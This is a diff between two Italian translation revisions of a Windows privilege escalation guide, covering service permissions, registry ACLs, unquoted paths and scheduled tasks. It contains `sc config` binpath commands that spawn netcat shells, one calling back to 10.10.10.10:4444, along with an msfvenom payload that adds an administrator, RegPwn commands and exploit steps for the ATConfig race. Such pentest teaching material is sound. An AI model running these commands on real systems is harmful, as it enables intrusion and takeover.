+Per un agente di monitoraggio NSClient++, un file `nsclient.ini` leggibile è un **indizio per l'analisi della configurazione**: potrebbe contenere credenziali web, mentre `boot.ini` può reindirizzare la configurazione altrove. Verificare l'account effettivo del servizio, il listener WEB e i criteri di accesso, nonché se il ruolo autenticato può modificare impostazioni o script. L'esecuzione con privilegi richiede inoltre `CheckExternalScripts` (o un altro percorso di esecuzione abilitato), un diritto effettivo di registrare o modificare un comando e un trigger che lo esegua con l'identità del servizio. Un listener limitato al loopback può comunque essere raggiungibile da un utente locale, ma il percorso del file, la password o il solo listener non dimostrano la presenza di tali diritti. Esaminare metadati e autorizzazioni senza visualizzare segreti né invocare l'API web durante l'enumerazione passiva. Consultare il [layout dei file di NSClient++](https://nsclient.org/docs/concepts/file-layout/), le [indicazioni sulla sicurezza di web e script](https://nsclient.org/docs/setup/securing/) e la [configurazione degli script esterni](https://nsclient.org/docs/reference/check/CheckExternalScripts/).
 
-Per un servizio il cui `ImagePath` è `nssm.exe`, esamina l'effettivo account di esecuzione del servizio e il valore `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application`: [NSSM memorizza lì l'applicazione figlia](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), mentre `AppDirectory` è la directory di lavoro configurata. Controlla l'eseguibile figlio e le ACL della directory padre prima di considerare le autorizzazioni del wrapper come l'intero confine del servizio. Un endpoint WCF o SOAP locale esposto da quel processo figlio è un'indicazione separata da approfondire: conferma che l'utente con privilegi inferiori possa raggiungere il listener, che l'operazione esatta accetti il suo input e che il processo figlio del servizio esegua l'operazione non sicura con un'identità superiore. L'account del servizio, un URL dell'endpoint o un percorso scrivibile, da soli, non provano un'escalation; evita di invocare operazioni del servizio durante l'enumerazione passiva.
+Per un servizio il cui `ImagePath` è `nssm.exe`, esaminare l'account effettivo con cui viene eseguito e il relativo valore `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application`: [NSSM vi memorizza l'applicazione figlia](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), mentre `AppDirectory` è la directory di lavoro configurata. Verificare gli ACL dell'eseguibile figlio e della directory padre prima di considerare le autorizzazioni del wrapper come l'intero perimetro di sicurezza del servizio. Un endpoint WCF o SOAP locale esposto da tale processo figlio costituisce un indizio di analisi separato: verificare che l'utente con privilegi inferiori possa raggiungere il listener, che l'operazione esatta accetti il suo input e che il processo figlio del servizio esegua l'operazione non sicura con un'identità di livello superiore. L'account del servizio, un URL di endpoint o un percorso scrivibile, da soli, non dimostrano un'escalation; evitare di invocare operazioni del servizio durante l'enumerazione passiva.
 
-Per un'operazione WCF personalizzata, traccia una stringa controllata dal chiamante fino a qualsiasi runspace PowerShell. [`Pipeline.Commands.AddScript` aggiunge testo di script](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript) e [`Pipeline.Invoke` esegue la pipeline](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). Un [`netTcpBinding` con credenziali di trasporto Windows](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) autentica il client, ma l'autorizzazione a chiamare quella **specifica** operazione e l'identità effettiva del runspace devono essere verificate separatamente. Un percorso dall'input di un chiamante con privilegi inferiori a `AddScript`, con un'identità del servizio superiore, costituisce un confine di esecuzione del codice; una porta in ascolto, un client autenticato o un metodo inutilizzato in un assembly non correlato, da soli, non sono prove. Esamina staticamente il servizio distribuito, il contratto, l'autorizzazione e le impostazioni di impersonificazione senza invocare l'endpoint durante l'enumerazione.
+Per un'operazione WCF personalizzata, seguire una stringa controllata dal chiamante fino a un eventuale runspace PowerShell. [`Pipeline.Commands.AddScript` aggiunge testo di script](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), e [`Pipeline.Invoke` esegue la pipeline](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). Un [`netTcpBinding` con credenziali di trasporto Windows](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) autentica il client, ma l'autorizzazione a chiamare quella **specifica** operazione e l'identità effettiva del runspace devono essere verificate separatamente. Un percorso dall'input di un chiamante con privilegi inferiori a `AddScript` eseguito con un'identità di servizio superiore costituisce un confine di esecuzione del codice; una porta in ascolto, un client autenticato o un metodo inutilizzato in un assembly non correlato, da soli, non sono prove. Esaminare staticamente il servizio distribuito, il contratto, le autorizzazioni e le impostazioni di impersonificazione, senza invocare l'endpoint durante l'enumerazione.
 
-I Service Triggers consentono a Windows di avviare un servizio al verificarsi di determinate condizioni (attività su named pipe/endpoint RPC, eventi ETW, disponibilità IP, collegamento di dispositivi, aggiornamento dei GPO, ecc.). Anche senza diritti SERVICE_START, spesso è possibile avviare servizi con privilegi attivando i relativi trigger. Consulta qui le tecniche di enumerazione e attivazione:
+I trigger dei servizi consentono a Windows di avviare un servizio al verificarsi di determinate condizioni (attività su named pipe/endpoint RPC, eventi ETW, disponibilità di IP, arrivo di dispositivi, aggiornamento dei criteri di gruppo e così via). Anche senza i diritti SERVICE_START, spesso è possibile avviare servizi privilegiati attivando i relativi trigger. Consultare qui le tecniche di enumerazione e attivazione:
 
 -
 {{#ref}}
 service-triggers.md
 {{#endref}}
 
-### Servizio di raccolta diagnostica di Visual Studio
+### <span class="translation-source-anchor" id="visual-studio-diagnostic-collector-service"></span>Servizio di raccolta diagnostica di Visual Studio
 
-Le installazioni di Visual Studio con strumenti C/C++ possono includere `VSStandardCollectorService150`, un servizio diagnostico configurato per essere eseguito come `LocalSystem`. [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) ha usato una race condition con junction e collegamento dell'object manager per reindirizzare il ripristino della DACL del servizio. L'escalation dimostrata richiedeva inoltre un percorso di riparazione MSI utilizzabile per Visual Studio Setup WMI Provider e il relativo target `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe`. Il componente è stato corretto a gennaio 2024.
+Le installazioni di Visual Studio con gli strumenti C/C++ possono includere `VSStandardCollectorService150`, un servizio diagnostico configurato per essere eseguito come `LocalSystem`. [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) ha sfruttato una race condition tra un junction e un collegamento dell’object manager per reindirizzare il ripristino di una DACL del servizio. L’escalation dimostrata richiedeva anche un percorso di riparazione MSI utilizzabile per Visual Studio Setup WMI Provider e la relativa destinazione `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe`. Il componente è stato corretto a gennaio 2024.
 
-Per un'analisi passiva, controlla l'account e il percorso binario di quel servizio, verifica se il percorso del compilatore Setup WMI esiste e controlla lo stato delle patch del componente installato. Una voce del servizio, la versione del prodotto Visual Studio o il solo file del compilatore non dimostrano che l'host sia vulnerabile. L'ispezione non richiede di avviare il servizio né di eseguire una riparazione.
+Per un triage passivo, esamina l’account e il percorso del binario di quel servizio, verifica se il percorso del compilatore Setup WMI esiste e controlla lo stato delle patch del componente installato. La sola presenza di una voce del servizio, della versione del prodotto Visual Studio o di un file del compilatore non dimostra che l’host sia vulnerabile. L’ispezione non richiede l’avvio del servizio né l’esecuzione di una riparazione.
 
 Ottieni un elenco dei servizi:
 
@@ -737,7 +737,7 @@ sc query
 Get-Service
 ```
 
-### Autorizzazioni
+### <span class="translation-source-anchor" id="permissions"></span>Autorizzazioni
 
 Puoi usare **sc** per ottenere informazioni su un servizio
 
@@ -745,13 +745,13 @@ Puoi usare **sc** per ottenere informazioni su un servizio
 sc qc <service_name>
 ```
 
-Si consiglia di disporre del binario **accesschk** di _Sysinternals_ per verificare il livello di privilegi richiesto per ogni servizio.
+Si consiglia di usare il binario **accesschk** di _Sysinternals_ per verificare il livello di privilegi richiesto per ogni servizio.
 
 ```bash
 accesschk.exe -ucqv <Service_Name> #Check rights for different groups
 ```
 
-È consigliabile verificare se il gruppo "Authenticated Users" può modificare qualche servizio:
+Si consiglia di verificare se "Authenticated Users" può modificare qualche servizio:
 
 ```bash
 accesschk.exe -uwcqv "Authenticated Users" * /accepteula
@@ -762,12 +762,12 @@ accesschk.exe -uwcqv "Todos" * /accepteula ::Spanish version
 
 [Puoi scaricare accesschk.exe per XP da qui](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
 
-### Abilitare il servizio
+### <span class="translation-source-anchor" id="enable-service"></span>Abilitare un servizio
 
-Se visualizzi questo errore (ad esempio con SSDPSRV):
+Se si verifica questo errore (ad esempio con SSDPSRV):
 
-_Errore di sistema 1058._\
-_Impossibile avviare il servizio perché è disabilitato o perché non è associato ad alcun dispositivo abilitato._
+_Si è verificato l’errore di sistema 1058._\
+_Impossibile avviare il servizio perché è disabilitato o perché non vi sono dispositivi abilitati associati._
 
 Puoi abilitarlo usando
 
@@ -776,17 +776,17 @@ sc config SSDPSRV start= demand
 sc config SSDPSRV obj= ".\LocalSystem" password= ""
 ```
 
-**Tieni presente che il servizio upnphost dipende da SSDPSRV per funzionare (per XP SP1)**
+**Considera che il servizio upnphost dipende da SSDPSRV per funzionare (per XP SP1)**
 
-**Un'altra soluzione alternativa** a questo problema consiste nell'eseguire:
+**Un’altra soluzione alternativa** a questo problema consiste nell’eseguire:
 
 ```
 sc.exe config usosvc start= auto
 ```
 
-### **Modificare il percorso del binario del servizio**
+### <span class="translation-source-anchor" id="modify-service-binary-path"></span>**Modificare il percorso del binario del servizio**
 
-Nello scenario in cui il gruppo "Authenticated users" dispone di **SERVICE_ALL_ACCESS** su un servizio, è possibile modificare il binario eseguibile del servizio. Per modificare ed eseguire sc:
+Nello scenario in cui il gruppo "Authenticated users" dispone dell’autorizzazione **SERVICE_ALL_ACCESS** su un servizio, è possibile modificare il file binario eseguibile del servizio. Per modificarlo ed eseguirlo, usa **sc**:
 
 ```bash
 sc config <Service_Name> binpath= "C:\nc.exe -nv 127.0.0.1 9988 -e C:\WINDOWS\System32\cmd.exe"
@@ -796,29 +796,29 @@ sc config <Service_Name> binpath= "cmd \c C:\Users\nc.exe 10.10.10.10 4444 -e cm
 sc config SSDPSRV binpath= "C:\Documents and Settings\PEPE\meter443.exe"
 ```
 
-### Riavviare il servizio
+### <span class="translation-source-anchor" id="restart-service"></span>Riavviare il servizio
 
 ```bash
 wmic service NAMEOFSERVICE call startservice
 net stop [service name] && net start [service name]
 ```
 
-I privilegi possono essere elevati tramite varie autorizzazioni:
+È possibile ottenere l’escalation dei privilegi tramite diverse autorizzazioni:
 
-- **SERVICE_CHANGE_CONFIG**: Consente di riconfigurare il binario del servizio.
-- **WRITE_DAC**: Consente di riconfigurare le autorizzazioni, permettendo di modificare le configurazioni del servizio.
-- **WRITE_OWNER**: Consente di acquisire la proprietà e riconfigurare le autorizzazioni.
-- **GENERIC_WRITE**: Eredita la capacità di modificare le configurazioni del servizio.
-- **GENERIC_ALL**: Eredita anch'esso la capacità di modificare le configurazioni del servizio.
+- **SERVICE_CHANGE_CONFIG**: consente di riconfigurare il binario del servizio.
+- **WRITE_DAC**: consente di riconfigurare le autorizzazioni, permettendo così di modificare la configurazione del servizio.
+- **WRITE_OWNER**: consente di acquisire la proprietà e riconfigurare le autorizzazioni.
+- **GENERIC_WRITE**: eredita la possibilità di modificare le configurazioni del servizio.
+- **GENERIC_ALL**: eredita anch'esso la possibilità di modificare le configurazioni del servizio.
 
-Per rilevare e sfruttare questa vulnerabilità, è possibile utilizzare _exploit/windows/local/service_permissions_.
+Per rilevare e sfruttare questa vulnerabilità, è possibile utilizzare _exploit/windows/local/service_permissions_ .
 
-### Autorizzazioni deboli sui binari dei servizi
+### <span class="translation-source-anchor" id="services-binaries-weak-permissions"></span>Autorizzazioni deboli sui file binari dei servizi
 
-Se un servizio viene eseguito come **`LocalSystem`**, **`LocalService`**, **`NetworkService`** o con un account di dominio con privilegi, ma **gli utenti con pochi privilegi possono modificare l'EXE del servizio o la cartella padre**, spesso è possibile dirottare il servizio **sostituendo il binario e riavviando il servizio**.
+Se un servizio viene eseguito come **`LocalSystem`**, **`LocalService`**, **`NetworkService`** o con un account di dominio privilegiato, ma **gli utenti con privilegi limitati possono modificare il file EXE del servizio o la cartella che lo contiene**, spesso è possibile dirottare il servizio **sostituendo il file binario e riavviando il servizio**.
 
-**Verifica se puoi modificare il binario eseguito da un servizio** oppure se hai **autorizzazioni di scrittura sulla cartella** in cui si trova il binario ([**DLL Hijacking**](dll-hijacking/index.html))**.**\
-Puoi ottenere l'elenco di tutti i binari eseguiti da un servizio usando **wmic** (non in system32) e verificare le tue autorizzazioni con **icacls**:
+**Verifica se puoi modificare il file binario eseguito da un servizio** o se disponi di **autorizzazioni di scrittura sulla cartella** in cui si trova il file binario ([**Dirottamento di DLL**](dll-hijacking/index.html)).\
+Puoi individuare tutti i file binari eseguiti dai servizi con **wmic** (non in system32) e verificare le tue autorizzazioni con **icacls**:
 
 ```bash
 for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> %temp%\perm.txt
@@ -826,7 +826,7 @@ for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^
 for /f eol^=^"^ delims^=^" %a in (%temp%\perm.txt) do cmd.exe /c icacls "%a" 2>nul | findstr "(M) (F) :\"
 ```
 
-Puoi anche usare **sc** e **icacls**:
+Puoi anche utilizzare **sc** e **icacls**:
 
 ```bash
 sc qc <service_name>
@@ -837,12 +837,12 @@ FOR /F "tokens=2 delims= " %i in (C:\Temp\Servicenames.txt) DO @echo %i >> C:\Te
 FOR /F %i in (C:\Temp\services.txt) DO @sc qc %i | findstr "BINARY_PATH_NAME" >> C:\Temp\path.txt
 ```
 
-Cerca ACL pericolose assegnate a **`Everyone`**, **`BUILTIN\Users`** o **`Authenticated Users`**, in particolare **`(F)`**, **`(M)`** o **`(W)`** sull'eseguibile del servizio o sulla directory che lo contiene. Una procedura pratica di abuso è:<sup>[[27]](#references)</sup>
+Cerca ACL pericolose assegnate a **`Everyone`**, **`BUILTIN\Users`** o **`Authenticated Users`**, in particolare **`(F)`**, **`(M)`**, o **`(W)`** sull'eseguibile del servizio o sulla directory che lo contiene. Una procedura pratica per sfruttare la vulnerabilità è:<sup>[[27]](#references)</sup>
 
 1. Verifica l'account del servizio e il percorso dell'eseguibile con `sc qc <service_name>`.
-2. Verifica che il binario sia scrivibile con `icacls <path>`.
-3. Sostituisci il binario del servizio con un payload o un binario di servizio dannoso valido.
-4. Riavvia il servizio con `sc stop <service_name> && sc start <service_name>` (oppure attendi un riavvio / un trigger del servizio).
+2. Verifica che il file binario sia scrivibile con `icacls <path>`.
+3. Sostituisci il file binario del servizio con un payload o un file binario di servizio dannoso valido.
+4. Riavvia il servizio con `sc stop <service_name> && sc start <service_name>` (oppure attendi un riavvio del sistema o l'attivazione di un trigger del servizio).
 
 Controlli automatizzati utili:<sup>[[28]](#references)</sup>
 
@@ -855,12 +855,12 @@ SharpUp.exe audit ModifiableServiceBinaries
 Invoke-PrivescCheck -Extended -Audit
 ```
 
-> Se il servizio non consente a un utente normale di riavviarlo, controlla se si avvia automaticamente all'avvio, se ha un'azione di ripristino che lo riavvia oppure se l'applicazione che lo usa può attivarlo indirettamente.
+> Se il servizio non consente a un utente normale di riavviarlo, verifica se si avvia automaticamente all'avvio del sistema, se dispone di un'azione di ripristino che lo riavvia oppure se l'applicazione che lo utilizza può attivarlo indirettamente.
 
-### Autorizzazioni di modifica delle chiavi del registro dei servizi
+### <span class="translation-source-anchor" id="services-registry-modify-permissions"></span>Autorizzazioni di modifica del registro dei servizi
 
-Dovresti controllare se puoi modificare le chiavi del registro di qualche servizio.\
-Puoi **controllare** le tue **autorizzazioni** su una **chiave del registro** di un servizio nel seguente modo:
+Dovresti verificare se puoi modificare una chiave del registro di un servizio.\
+Puoi **verificare** le tue **autorizzazioni** sulla **chiave del registro** di un servizio eseguendo:
 
 ```bash
 reg query hklm\System\CurrentControlSet\Services /s /v imagepath #Get the binary paths of the services
@@ -871,43 +871,43 @@ for /f %a in ('reg query hklm\system\currentcontrolset\services') do del %temp%\
 get-acl HKLM:\System\CurrentControlSet\services\* | Format-List * | findstr /i "<Username> Users Path Everyone"
 ```
 
-Il test di autorizzazione originale era formulato così:
+Il test delle autorizzazioni originale era formulato così:
 
-Occorre verificare se **Authenticated Users** o **NT AUTHORITY\INTERACTIVE** dispongono dei permessi `FullControl`. In tal caso, è possibile modificare il binario eseguito dal servizio.
+Verifica se **Authenticated Users** o **NT AUTHORITY\INTERACTIVE** dispongono delle autorizzazioni `FullControl`. In tal caso, è possibile modificare il file binario eseguito dal servizio.
 
-Verifica se **Authenticated Users** o **NT AUTHORITY\INTERACTIVE** dispongono di autorizzazioni di scrittura nel registry sulla chiave di un servizio specifico. Una voce ACL, da sola, non dimostra che l'accesso sia effettivo: contano le voci di negazione, il token corrente e le autorizzazioni ereditate. I diritti sulla chiave del registry sono distinti dai diritti `SERVICE_CHANGE_CONFIG` e `SERVICE_START` sull'oggetto servizio. L'escalation richiede inoltre un campo utilizzabile nella configurazione del servizio, un modo per avviarlo e un'identità del servizio con privilegi superiori. Consulta i riferimenti Microsoft sui [diritti delle chiavi del registry](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) e sui [diritti di accesso ai servizi](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights).
+Verifica se **Authenticated Users** o **NT AUTHORITY\INTERACTIVE** dispongono di autorizzazioni del Registro che consentono la scrittura su una determinata chiave del servizio. Una voce ACL, da sola, non dimostra l'accesso effettivo: contano le voci di negazione, il token corrente e le autorizzazioni ereditate. I diritti sulla chiave del Registro sono distinti dai diritti `SERVICE_CHANGE_CONFIG` e `SERVICE_START` sull'oggetto del servizio. Per l'escalation servono inoltre un campo della configurazione del servizio utilizzabile, un modo per avviare il servizio e un'identità del servizio con privilegi maggiori. Consulta la [documentazione sui diritti delle chiavi del Registro](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) e il [riferimento sui diritti di accesso ai servizi](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) di Microsoft.
 
-Per modificare il percorso del binario eseguito:
+Per modificare il percorso del file binario eseguito:
 
 ```bash
 reg add HKLM\SYSTEM\CurrentControlSet\services\<service_name> /v ImagePath /t REG_EXPAND_SZ /d C:\path\new\binary /f
 ```
 
-### Race di symlink del registro per scrivere valori arbitrari in HKLM (ATConfig)
+### <span class="translation-source-anchor" id="registry-symlink-race-to-arbitrary-hklm-value-write-atconfig"></span>Race condition su un collegamento simbolico del Registro per scrivere un valore arbitrario in HKLM (ATConfig)
 
-Alcune funzionalità di Accessibilità di Windows creano chiavi **ATConfig** per utente, che in seguito vengono copiate da un processo **SYSTEM** in una chiave di sessione HKLM. Una **race condition** con un **link simbolico** del registro può reindirizzare questa scrittura privilegiata verso **qualsiasi percorso HKLM**, fornendo una primitiva di **scrittura arbitraria di valori** in HKLM.<sup>[[18]](#references)</sup>
+Alcune funzionalità di accessibilità di Windows creano chiavi **ATConfig** per utente, che vengono successivamente copiate da un processo **SYSTEM** in una chiave di sessione HKLM. Una **race condition su un collegamento simbolico** del Registro può reindirizzare tale scrittura privilegiata a **qualsiasi percorso HKLM**, consentendo di scrivere valori **arbitrari** in HKLM.<sup>[[18]](#references)</sup>
 
-Percorsi chiave (esempio: Tastiera su schermo `osk`):
+Percorsi delle chiavi (esempio: tastiera su schermo `osk`):
 
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` elenca le funzionalità di Accessibilità installate.
-- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` contiene la configurazione controllata dall'utente.
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` viene creata durante l'accesso o le transizioni al desktop protetto ed è scrivibile dall'utente.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` elenca le funzionalità di accessibilità installate.
+- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` archivia la configurazione controllata dall'utente.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` viene creata durante l'accesso o il passaggio al desktop protetto ed è scrivibile dall'utente.
 
-Flusso di attacco (CVE-2026-24291 / ATConfig):
+Procedura di abuso (CVE-2026-24291 / ATConfig):
 
-1. Imposta il valore **HKCU ATConfig** che vuoi far scrivere a SYSTEM.
-2. Attiva la copia al desktop protetto (ad es., **LockWorkstation**), che avvia il flusso del broker AT.
-3. **Vinco la race** impostando un **oplock** su `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml`; quando scatta l'oplock, sostituisci la chiave **HKLM Session ATConfig** con un **link del registro** verso una destinazione HKLM protetta.
-4. SYSTEM scrive il valore scelto dall'attaccante nel percorso HKLM reindirizzato.
+1. Imposta il valore **ATConfig in HKCU** che vuoi venga scritto da SYSTEM.
+2. Attiva la copia nel desktop protetto (ad es., **LockWorkstation**), avviando così il flusso del broker AT.
+3. **Vinci la race condition** impostando un **oplock** su `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml`; quando scatta l'oplock, sostituisci la chiave **ATConfig di sessione HKLM** con un **collegamento del Registro** a una chiave HKLM protetta.
+4. SYSTEM scrive il valore scelto dall'autore dell'attacco nel percorso HKLM reindirizzato.
 
-Una volta ottenuta la scrittura arbitraria di valori in HKLM, passa a LPE sovrascrivendo i valori di configurazione dei servizi:
+Una volta ottenuta la possibilità di scrivere valori arbitrari in HKLM, passa all'escalation dei privilegi locali sovrascrivendo i valori di configurazione dei servizi:
 
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\ImagePath` (EXE/riga di comando)
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\Parameters\ServiceDll` (DLL)
 
-Scegli un servizio che un utente normale può avviare (ad es., **`msiserver`**) e attivalo dopo la scrittura. **Nota:** l'implementazione pubblica dell'exploit **blocca la workstation** durante la race.
+Scegli un servizio che un utente normale possa avviare (ad es., **`msiserver`**) e avvialo dopo la scrittura. **Nota:** l'implementazione pubblica dell'exploit **blocca la workstation** durante la race condition.
 
-Strumenti di esempio (RegPwn BOF / standalone):<sup>[[19]](#references)</sup>
+Strumenti di esempio (RegPwn BOF / autonomo):<sup>[[19]](#references)</sup>
 
 ```bash
 beacon> regpwn C:\payload.exe SYSTEM\CurrentControlSet\Services\msiserver ImagePath
@@ -915,20 +915,20 @@ beacon> regpwn C:\evil.dll SYSTEM\CurrentControlSet\Services\SomeService\Paramet
 net start msiserver
 ```
 
-### Autorizzazioni AppendData/AddSubdirectory nel registry dei servizi
+### <span class="translation-source-anchor" id="services-registry-appenddataaddsubdirectory-permissions"></span>Autorizzazioni AppendData/AddSubdirectory del Registro dei servizi
 
-Se disponi di questa autorizzazione su un registry, significa che **puoi creare sotto-registry a partire da questo**. Nel caso dei servizi Windows, è **sufficiente per eseguire codice arbitrario**:
+Se disponi di questa autorizzazione su un registro, significa che **puoi creare sottochiavi del registro**. Nel caso dei servizi Windows, questo è **sufficiente per eseguire codice arbitrario:**
 
 
 {{#ref}}
 appenddata-addsubdirectory-permission-over-service-registry.md
 {{#endref}}
 
-### Unquoted Service Paths
+### <span class="translation-source-anchor" id="unquoted-service-paths"></span>Percorsi dei servizi senza virgolette
 
-Se il percorso di un eseguibile non è racchiuso tra virgolette, Windows proverà a eseguire ogni parte che termina prima di uno spazio.
+Se il percorso di un eseguibile non è racchiuso tra virgolette, Windows proverà a eseguire ogni percorso che termina prima di uno spazio.
 
-Ad esempio, per il percorso _C:\Program Files\Some Folder\Service.exe_, Windows proverà a eseguire:
+Ad esempio, per il percorso `C:\Program Files\Some Folder\Service.exe`, Windows proverà a eseguire:
 
 ```bash
 C:\Program.exe
@@ -936,7 +936,7 @@ C:\Program Files\Some.exe
 C:\Program Files\Some Folder\Service.exe
 ```
 
-Elenca tutti i percorsi dei servizi non racchiusi tra virgolette, escludendo quelli appartenenti ai servizi Windows integrati:
+Elenca tutti i percorsi dei servizi senza virgolette, escludendo quelli appartenenti ai servizi Windows integrati:
 
 ```bash
 wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v "C:\Windows" | findstr /i /v '\"'
@@ -958,35 +958,35 @@ for /f "tokens=2" %%n in ('sc query state^= all^| findstr SERVICE_NAME') do (
 gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode | Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*'} | select PathName,DisplayName,Name
 ```
 
-**Puoi rilevare e sfruttare** questa vulnerabilità con metasploit: `exploit/windows/local/trusted\_service\_path` Puoi creare manualmente un binario di servizio con metasploit:
+**Puoi rilevare e sfruttare** questa vulnerabilità con Metasploit: `exploit/windows/local/trusted\_service\_path` Puoi creare manualmente un file binario del servizio con Metasploit:
 
 ```bash
 msfvenom -p windows/exec CMD="net localgroup administrators username /add" -f exe-service -o service.exe
 ```
 
-### Azioni di ripristino
+### <span class="translation-source-anchor" id="recovery-actions"></span>Azioni di ripristino
 
-Windows consente agli utenti di specificare le azioni da eseguire in caso di errore di un servizio. Questa funzionalità può essere configurata per puntare a un file binario. Se questo file binario può essere sostituito, potrebbe essere possibile elevare i privilegi. Ulteriori dettagli sono disponibili nella [documentazione ufficiale](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>).
+Windows consente agli utenti di specificare le azioni da eseguire in caso di errore di un servizio. Questa funzionalità può essere configurata in modo da puntare a un file binario. Se questo file binario può essere sostituito, potrebbe essere possibile elevare i privilegi. Ulteriori dettagli sono disponibili nella [documentazione ufficiale](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>).
 
-## Destinazioni degli script delle attività pianificate
+## <span class="translation-source-anchor" id="scheduled-task-script-targets"></span>Destinazioni degli script delle attività pianificate
 
-Per un'attività abilitata che esegue `cmd.exe /c` con un file `.bat` o `.cmd`, controlla lo script indicato negli **argomenti dell'azione**, oltre a `cmd.exe`. Lo stesso vale per l'argomento file esplicito di un interprete, ad esempio `-File` in PowerShell. Se un file batch pianificato contiene una chiamata letterale a PowerShell con `-File`, controlla anche l'ACL dello script specificato; variabili, condizioni e concatenazioni di comandi richiedono un'analisi manuale. Uno script o una directory principale modificabile dal chiamante costituisce una pista per l'esecuzione tra account solo quando il principal configurato per l'attività è diverso dal chiamante e l'attività raggiunge effettivamente quell'azione. Un ACL che consente solo l'aggiunta può essere rilevante per gli script, ma un `exit` precedente o un altro flusso di controllo potrebbe rendere irraggiungibili le righe aggiunte. Verifica gli ACL effettivi, il [contesto di esecuzione dell'attività](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), la directory di lavoro, il trigger e i criteri di controllo delle applicazioni prima di affermare che sia possibile elevare i privilegi. L'inventario non deve modificare lo script né avviare l'attività.
+Per un'attività abilitata che esegue `cmd.exe /c` con un file `.bat` o `.cmd`, controlla lo script indicato negli **argomenti dell'azione** , oltre a `cmd.exe`. Lo stesso vale per l'argomento file esplicito di un interprete, ad esempio `-File` di PowerShell. Se un file batch pianificato contiene una chiamata letterale a PowerShell `-File`, controlla anche l'ACL dello script a cui fa riferimento; variabili, condizioni e concatenazioni di comandi richiedono un'analisi manuale. Uno script o una directory padre modificabili dal chiamante costituiscono una pista per l'esecuzione tra account solo se il principal configurato per l'attività è diverso dal chiamante e l'attività raggiunge effettivamente quell'azione. Un'ACL che consente solo l'aggiunta può essere rilevante per gli script, ma un `exit` precedente o un altro flusso di controllo potrebbe rendere irraggiungibili le righe aggiunte. Prima di affermare che è possibile elevare i privilegi, verifica le ACL effettive, il [contesto di esecuzione dell'attività](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), la directory di lavoro, il trigger e i criteri di controllo delle applicazioni. L'inventario non deve modificare lo script né avviare l'attività.
 
-## Stream denominati nei file accessibili
+## <span class="translation-source-anchor" id="named-streams-on-accessible-files"></span>Flussi denominati nei file accessibili
 
-In NTFS, un file leggibile può avere uno stream `:$DATA` denominato, il cui contenuto non viene mostrato da un normale elenco di directory. Per un insieme ridotto e pertinente di file di backup o configurazione accessibili, esamina i **nomi e le dimensioni** degli stream prima di aprirne il contenuto; Windows li espone tramite [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams) e PowerShell tramite [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item). Un nome di stream che suggerisce la presenza di un segreto è solo una pista. Verifica l'accesso effettivo in lettura al file, il supporto degli stream da parte del filesystem, la presenza nello stream di credenziali utilizzabili e l'account con cui queste si autenticano effettivamente. Evita scansioni ricorsive degli stream e di stamparne il contenuto durante l'enumerazione di routine.
